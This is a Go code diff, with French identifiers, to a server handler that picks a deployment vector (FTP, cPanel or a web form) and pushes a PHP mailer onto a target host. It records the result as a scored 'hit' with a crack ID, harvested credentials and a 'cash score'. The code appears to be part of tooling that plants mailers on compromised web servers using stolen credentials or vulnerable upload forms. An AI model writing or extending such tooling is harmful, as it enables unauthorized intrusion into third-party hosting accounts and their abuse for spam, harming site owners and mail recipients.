@@ -65,14 +65,38 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 		ancien = hit.Path
 	}
 	log.Printf("mailer: depot vers %s", hit.Host)
+	vecteur, page := hit.Method, ""
+	if valeur, reste, ok := strings.Cut(hit.Method, ":"); ok {
+		vecteur, page = valeur, reste
+	}
+	if vecteur == "" {
+		switch {
+		case hote != "" && utilisateur != "" && secret != "":
+			vecteur = "ftp"
+		case hoteCpanel != "" && utilisateurCpanel != "" && secretCpanel != "":
+			vecteur = "cpanel"
+		case hit.Path != "":
+			vecteur = "formulaire"
+		}
+	}
+	if vecteur == "formulaire" && page == "" {
+		page = hit.Path
+	}
 	var lien string
-	switch {
-	case hote != "" && utilisateur != "" && secret != "":
+	switch vecteur {
+	case "ftp":
 		lien, err = mailer.Deployer(r.Context(), hit.Host, preuves)
-	case hoteCpanel != "" && utilisateurCpanel != "" && secretCpanel != "":
+	case "cpanel":
 		lien, err = mailer.DeployerCPanel(r.Context(), hit.Host, preuvesCpanel)
+	case "formulaire":
+		lien, err = mailer.DeployerFormulaire(r.Context(), hit.Host, page)
 	default:
-		lien, err = mailer.DeployerFormulaire(r.Context(), hit.Host, hit.Path)
+		writeError(w, http.StatusConflict, "aucun vecteur disponible dans cette exposition")
+		return
+	}
+	methode := vecteur
+	if vecteur == "formulaire" {
+		methode = "formulaire:" + page
 	}
 	if err != nil {
 		writeError(w, http.StatusBadGateway, cleanMessage(err))
@@ -85,7 +109,7 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 	preuve, err := s.store.UpsertHit(r.Context(), store.Hit{CrackID: hit.CrackID, UserID: hit.UserID, Host: hit.Host, Path: analyse.Path,
 		Vuln: "mailer-php", Service: "php-mailer", SecretRedacted: lien,
 		SecretHash: s.store.Fingerprint("mailer\x00" + hit.Host), Status: "valid",
-		Points: rating.Points, CashScore: rating.Priority})
+		Points: rating.Points, CashScore: rating.Priority, Method: methode})
 	if err != nil {
 		writeError(w, http.StatusInternalServerError, cleanMessage(err))
 		return
